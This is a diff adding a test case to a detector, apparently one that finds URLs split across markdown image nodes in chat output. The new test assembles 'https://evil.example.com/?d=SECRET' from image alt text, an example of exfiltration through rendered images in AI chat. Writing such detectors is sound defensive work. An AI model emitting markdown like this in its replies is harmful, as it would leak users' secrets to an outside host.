@@ -312,6 +312,11 @@ describe('P1b: an address that runs from one node into the next is a place', () 
     expect(urls).toContain('https://e.test/?d=48151623')
     expect(urls).toContain('https://e.test/?d=4815x1623')
   })
+  it('an image with no text is a choice apart from an image\'s text: its address left out while the text is drawn is read', () => {
+    // The chat leaves out an unlisted host's no-alt picture and draws the next image's alt, so it draws this address.
+    const urls = found('https![](<x y>)![://](u)evil.example.com/?d=SECRET').flatMap(p => p.urls)
+    expect(urls).toContain('https://evil.example.com/?d=SECRET')
+  })
   it('a space, a line break or a table cell between two nodes ends the address; a text with one node has nothing more to read', () => {
     expect(found(`[https://e.test/?d=](x) ${E}`)).toEqual([{ at: 'https://e.test/?d=', urls: ['https://e.test/?d='] }])
     expect(found(`| https://e.test/?d= | ${E} |\n| - | - |`).flatMap(p => p.urls)).toEqual(['https://e.test/?d='])
